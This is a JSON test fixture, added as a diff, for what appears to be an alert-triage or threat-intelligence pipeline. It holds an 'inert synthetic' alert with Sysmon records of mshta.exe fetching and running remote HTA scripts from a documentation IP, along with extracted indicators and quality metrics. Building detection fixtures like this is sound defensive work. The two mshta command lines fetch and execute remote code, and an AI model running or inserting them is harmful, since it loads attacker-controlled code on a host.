@@ -1,0 +1,400 @@
+{
+  "case_id": "syn_02_mshta_remote_hta",
+  "st1": {
+    "ticket_id": "e294ff82-e4df-5e8a-92e0-bc893e0221ce",
+    "ingestion_source": "alert_replay",
+    "created_at": "2026-12-06T07:03:42.584301Z",
+    "telemetry": {
+      "url": null,
+      "domain": null,
+      "page_title": "MSHTA Remote HTA Execution",
+      "page_context": "Inert synthetic scenario: mshta.exe fetching and executing a remote HTA script.\nSysmon process_creation observed Image = \"C:\\Windows\\System32\\mshta.exe\" and CommandLine = \"mshta.exe http://198.51.100.42/update.hta\"\nSysmon process_creation observed Image = \"C:\\Windows\\SysWOW64\\mshta.exe\" and CommandLine = \"mshta.exe https://198.51.100.42/loader.hta\"",
+      "referrer": null,
+      "user_agent": null
+    },
+    "iocs": [
+      {
+        "type": "url",
+        "value": "http://198.51.100.42/update.hta",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "url",
+        "value": "https://198.51.100.42/loader.hta",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "C:\\Windows\\System32\\mshta.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "C:\\Windows\\SysWOW64\\mshta.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "mshta.exe http://198.51.100.42/update.hta",
+        "extraction_source": "raw_text",
+        "confidence": 0.95,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "mshta.exe https://198.51.100.42/loader.hta",
+        "extraction_source": "raw_text",
+        "confidence": 0.95,
+        "tags": []
+      },
+      {
+        "type": "other",
+        "value": "mshta.exe",
+        "extraction_source": "raw_text",
+        "confidence": 1.0,
+        "tags": [
+          "strict_file_extension"
+        ]
+      }
+    ],
+    "cti_matches": [],
+    "mitre_mapping": [],
+    "evidence_scores": {},
+    "llm_claims": [],
+    "verification_results": [],
+    "graph_reasoning_score": null,
+    "reasoning_paths": [],
+    "final_confidence": null,
+    "verdict": "unknown",
+    "severity": "info",
+    "generated_rules": [],
+    "recommendation": null,
+    "title": "MSHTA Remote HTA Execution",
+    "description": "Inert synthetic scenario: mshta.exe fetching and executing a remote HTA script.\nSysmon process_creation observed Image = \"C:\\Windows\\System32\\mshta.exe\" and CommandLine = \"mshta.exe http://198.51.100.42/update.hta\"\nSysmon process_creation observed Image = \"C:\\Windows\\SysWOW64\\mshta.exe\" and CommandLine = \"mshta.exe https://198.51.100.42/loader.hta\"",
+    "source_url": null,
+    "source_domain": null,
+    "analyst_note": "",
+    "captured_at": null,
+    "ingested_at": "2026-12-06T07:03:42.584301Z",
+    "observables": [
+      {
+        "type": "url",
+        "raw_value": "http://198.51.100.42/update.hta",
+        "normalized_value": "http://198.51.100.42/update.hta",
+        "extraction_source": "raw_text",
+        "char_span": [
+          182,
+          213
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "http://198.51.100.42/update.hta",
+            "char_span": [
+              182,
+              213
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "url",
+        "raw_value": "https://198.51.100.42/loader.hta",
+        "normalized_value": "https://198.51.100.42/loader.hta",
+        "extraction_source": "raw_text",
+        "char_span": [
+          317,
+          349
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "https://198.51.100.42/loader.hta",
+            "char_span": [
+              317,
+              349
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\mshta.exe",
+        "normalized_value": "C:\\Windows\\System32\\mshta.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          122,
+          151
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Windows\\System32\\mshta.exe",
+            "char_span": [
+              122,
+              151
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\SysWOW64\\mshta.exe",
+        "normalized_value": "C:\\Windows\\SysWOW64\\mshta.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          257,
+          286
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "C:\\Windows\\SysWOW64\\mshta.exe",
+            "char_span": [
+              257,
+              286
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "command_line",
+        "raw_value": "mshta.exe http://198.51.100.42/update.hta",
+        "normalized_value": "mshta.exe http://198.51.100.42/update.hta",
+        "extraction_source": "raw_text",
+        "char_span": [
+          172,
+          213
+        ],
+        "confidence": 0.95,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "mshta.exe http://198.51.100.42/update.hta",
+            "char_span": [
+              172,
+              213
+            ],
+            "confidence": 0.95
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "command_line",
+        "raw_value": "mshta.exe https://198.51.100.42/loader.hta",
+        "normalized_value": "mshta.exe https://198.51.100.42/loader.hta",
+        "extraction_source": "raw_text",
+        "char_span": [
+          307,
+          349
+        ],
+        "confidence": 0.95,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "mshta.exe https://198.51.100.42/loader.hta",
+            "char_span": [
+              307,
+              349
+            ],
+            "confidence": 0.95
+          }
+        ],
+        "tags": []
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "mshta.exe",
+        "normalized_value": "mshta.exe",
+        "extraction_source": "raw_text",
+        "char_span": [
+          26,
+          35
+        ],
+        "confidence": 1.0,
+        "validation_status": "valid",
+        "normalization_actions": [
+          "typed_context_extraction"
+        ],
+        "network_scope": null,
+        "role": "INDICATOR",
+        "occurrences": [
+          {
+            "source": "raw_text",
+            "raw_value": "mshta.exe",
+            "char_span": [
+              26,
+              35
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "mshta.exe",
+            "char_span": [
+              172,
+              181
+            ],
+            "confidence": 1.0
+          },
+          {
+            "source": "raw_text",
+            "raw_value": "mshta.exe",
+            "char_span": [
+              307,
+              316
+            ],
+            "confidence": 1.0
+          }
+        ],
+        "tags": [
+          "strict_file_extension"
+        ]
+      }
+    ],
+    "quality": {
+      "status": "PASS",
+      "quality_score": 0.9175,
+      "completeness_score": 0.85,
+      "observable_validity_score": 1.0,
+      "content_signal_score": 1.0,
+      "provenance_completeness": 0.7,
+      "valid_observable_count": 7,
+      "invalid_observable_count": 0,
+      "duplicate_observable_count": 2,
+      "observable_candidates_truncated": 0,
+      "pre_extraction_truncation_count": 0,
+      "warnings": [],
+      "errors": [],
+      "rejected_observables": [],
+      "quality_gate_passed": true
+    },
+    "ingestion_provenance": {
+      "ingestion_source": "alert_replay",
+      "source_url": null,
+      "captured_at": null,
+      "ingested_at": "2026-12-06T07:03:42.584301Z",
+      "parser_version": "1.0",
+      "normalization_version": "1.0",
+      "raw_content_hash": "4b5905e73c2b7a8b573e6c26ca909e6ad6ffd78bb317ae8625dd2b84e4fc21c9",
+      "submitted_observable_count": 0,
+      "extracted_observable_count": 9,
+      "observable_candidates_total": 9,
+      "observable_candidates_processed": 9,
+      "observable_candidates_truncated": 0,
+      "raw_text_extraction_truncated": false,
+      "analyst_note_extraction_truncated": false,
+      "submitted_observables_truncated": 0,
+      "pre_extraction_truncation_count": 0
+    },
+    "normalization_metadata": {
+      "content_trust": "untrusted_external_text",
+      "config_hash": "4114635f40fd637f57afb9d22fef34f3604b905298c2c8c835bad944aca11463",
+      "duplicate_observables_collapsed": 2,
+      "rejected_observables_count": 0,
+      "refanged_observables_count": 0,
+      "normalized_observables_with_actions_count": 5,
+      "observable_candidates_total": 9,
+      "observable_candidates_processed": 9,
+      "observable_candidates_truncated": 0,
+      "raw_text_extraction_truncated": false,
+      "analyst_note_extraction_truncated": false,
+      "submitted_observables_truncated": 0,
+      "pre_extraction_truncation_count": 0
+    }
+  },
+  "st2_summary": {
+    "grounded_evidence": 0,
+    "grounded_entities": 0,
+    "grounded_attacks": 0
+  },
+  "retrieval_rrf_ids": [
+    "ef10c0d5-33c5-56a5-b546-94838116f870",
+    "b4644d72-dabd-5b0b-aca7-fd715f092b7e",
+    "f0d0aab9-9f2a-5b7f-9109-f7f487344cf9",
+    "e4bacbee-9613-5fc2-98fc-e3bef73d4866",
+    "7152d49c-d672-58f3-bc3a-ab7feb3b7da1",
+    "c44c3b21-ceb1-5243-aeed-2ebde9205072",
+    "cbaba5e5-c093-525b-a181-6c255ac63382",
+    "6afed0ba-f8b4-5a2d-97b6-d6b1e1bbbc04",
+    "a2cb0eb2-5c35-56e9-be3f-7c75800a46e7",
+    "91448f00-5dd2-5e13-984e-af8ffed6f781"
+  ],
+  "fusion_m2_ids": [
+    "ef10c0d5-33c5-56a5-b546-94838116f870",
+    "b4644d72-dabd-5b0b-aca7-fd715f092b7e",
+    "f0d0aab9-9f2a-5b7f-9109-f7f487344cf9",
+    "7152d49c-d672-58f3-bc3a-ab7feb3b7da1",
+    "c44c3b21-ceb1-5243-aeed-2ebde9205072",
+    "6afed0ba-f8b4-5a2d-97b6-d6b1e1bbbc04",
+    "91448f00-5dd2-5e13-984e-af8ffed6f781",
+    "e4bacbee-9613-5fc2-98fc-e3bef73d4866",
+    "cbaba5e5-c093-525b-a181-6c255ac63382",
+    "a2cb0eb2-5c35-56e9-be3f-7c75800a46e7"
+  ],
+  "fusion_m3_ids": [
+    "ef10c0d5-33c5-56a5-b546-94838116f870",
+    "b4644d72-dabd-5b0b-aca7-fd715f092b7e",
+    "f0d0aab9-9f2a-5b7f-9109-f7f487344cf9",
+    "7152d49c-d672-58f3-bc3a-ab7feb3b7da1",
+    "c44c3b21-ceb1-5243-aeed-2ebde9205072",
+    "6afed0ba-f8b4-5a2d-97b6-d6b1e1bbbc04",
+    "91448f00-5dd2-5e13-984e-af8ffed6f781",
+    "e4bacbee-9613-5fc2-98fc-e3bef73d4866",
+    "cbaba5e5-c093-525b-a181-6c255ac63382",
+    "a2cb0eb2-5c35-56e9-be3f-7c75800a46e7"
+  ]
+}
